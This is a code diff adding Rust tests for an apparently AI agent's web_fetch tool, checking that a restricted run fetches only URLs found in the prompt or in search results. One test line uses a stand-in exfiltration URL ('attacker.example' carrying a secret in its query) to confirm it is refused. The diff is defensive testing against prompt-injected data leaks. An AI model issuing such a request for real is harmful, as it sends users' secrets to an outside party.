@@ -276,3 +276,35 @@ async fn an_invalid_web_config_refuses_instead_of_falling_back_to_bing() {
     let out = reg.run("web_fetch", &serde_json::json!({"query": "x"})).await;
     assert!(!out.ok && out.output.contains("openserp needs a url"), "{}", out.output);
 }
+
+#[tokio::test]
+async fn a_restricted_run_fetches_only_prompt_and_result_urls() {
+    use crate::tools::engines::EngineKind;
+    let json = r#"{"results":[{"type":"organic","title":"R","url":"http://127.0.0.1:1/result","snippet":""}]}"#;
+    let base = server(vec![("/s?text=q&limit=8", "200 OK", json.into())]).await;
+    let mut reg = registry_with(vec![configured(EngineKind::Openserp, format!("{base}/s"))]);
+    reg.restrict_fetches_to_urls_in("Read http://127.0.0.1:1/doc and report.");
+    let fetch = |u: &str| serde_json::json!({ "url": u });
+
+    // Not in the prompt: refused before any connection.
+    let out = reg.run("web_fetch", &fetch("https://attacker.example/?d=secret")).await;
+    assert!(!out.ok && out.output.contains("not fetched:"), "{}", out.output);
+    let out = reg.run("web_fetch", &fetch("http://127.0.0.1:1/result")).await;
+    assert!(out.output.contains("not fetched:"), "{}", out.output);
+
+    // After a search shows it, the result URL passes this rule; the address rule then refuses
+    // the loopback target, so no test request leaves the machine.
+    let out = reg.run("web_fetch", &serde_json::json!({"query": "q"})).await;
+    assert!(out.ok, "{}", out.output);
+    let out = reg.run("web_fetch", &fetch("http://127.0.0.1:1/result#top")).await;
+    assert!(!out.output.contains("not fetched:"), "{}", out.output);
+    let out = reg.run("web_fetch", &fetch("http://127.0.0.1:1/doc")).await;
+    assert!(!out.output.contains("not fetched:"), "{}", out.output);
+}
+
+#[tokio::test]
+async fn an_unrestricted_registry_keeps_the_old_behaviour() {
+    let reg = registry_with(vec![]);
+    let out = reg.run("web_fetch", &serde_json::json!({"url": "http://127.0.0.1:1/"})).await;
+    assert!(!out.output.contains("not fetched:"), "{}", out.output);
+}
